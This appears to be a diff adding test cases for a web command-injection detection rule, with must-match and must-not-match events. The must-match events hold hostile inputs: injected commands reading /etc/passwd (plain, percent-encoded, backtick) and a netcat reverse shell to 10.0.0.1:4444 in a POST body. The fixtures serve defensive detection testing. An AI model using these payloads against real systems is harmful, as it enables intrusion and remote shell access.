@@ -1,0 +1,27 @@
+rule: web_command_injection.yml
+must_match:
+  - name: semicolon then cat
+    event:
+      url_query: "cmd=;cat /etc/passwd"
+  - name: percent-encoded, seen via the decoded column
+    event:
+      url_query: "cmd=%3Bcat%20/etc/passwd"
+      decoded: "cmd=;cat /etc/passwd"
+  - name: backtick subshell
+    event:
+      url_query: "x=`cat /etc/passwd`"
+  - name: reverse shell attempt in a body
+    event:
+      method: POST
+      url_path: /api/exec
+      request_body: '{"c":"nc -e /bin/sh 10.0.0.1 4444"}'
+must_not_match:
+  - name: a benign page about shells
+    event:
+      url_path: /blog/bash-tips
+  - name: a search for the word whoami with no metacharacter
+    event:
+      url_query: "q=whoami"
+  - name: a category filter
+    event:
+      url_query: "cat=juices"
